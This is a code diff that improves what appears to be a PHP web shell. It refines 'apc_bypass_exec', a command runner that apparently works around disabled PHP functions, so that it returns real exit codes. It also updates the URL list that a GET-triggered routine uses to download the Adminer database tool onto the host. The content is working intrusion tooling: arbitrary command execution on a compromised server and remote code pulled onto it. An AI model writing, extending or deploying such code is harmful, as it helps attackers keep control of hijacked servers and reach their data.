@@ -836,7 +836,13 @@ function apc_bypass_exec($cmd, $cwd = '', $ldSo = ''){
                 @pcntl_waitpid($pid, $st);
                 $out = (string)@file_get_contents($tmp);
                 @unlink($tmp);
-                return ['ok'=>true,'output'=>$out,'code'=>0,'runner'=>'pcntl_exec','tried'=>$tried];
+                $code = 0;
+                if (function_exists('pcntl_wifexited') && @pcntl_wifexited($st)) {
+                    $code = (int)@pcntl_wexitstatus($st);
+                } elseif (function_exists('pcntl_wifsignaled') && @pcntl_wifsignaled($st)) {
+                    $code = 128 + (int)@pcntl_wtermsig($st);
+                }
+                return ['ok'=>true,'output'=>$out,'code'=>$code,'runner'=>'pcntl_exec','tried'=>$tried];
             }
             @unlink($tmp);
         }
@@ -1161,9 +1167,11 @@ if (isset($_GET['adminer'])) {
     if (!is_file($target)) {
         $src = '';
         $urls = [
-            'https://www.adminer.org/latest.php',
+            'https://www.adminer.org/latest-mysql.php',      // paling kecil (MySQL only, ~445KB)
             'https://www.adminer.org/latest-en.php',
-            'https://raw.githubusercontent.com/vrana/adminer/master/adminer.php',
+            'https://www.adminer.org/latest.php',
+            'https://github.com/vrana/adminer/releases/download/v6.3.2/adminer-6.3.2-mysql-en.php',
+            'https://github.com/adminerevo/adminerevo/releases/download/v4.8.4/adminer-4.8.4.php',
         ];
         foreach ($urls as $u) {
             if ($src !== '') break;
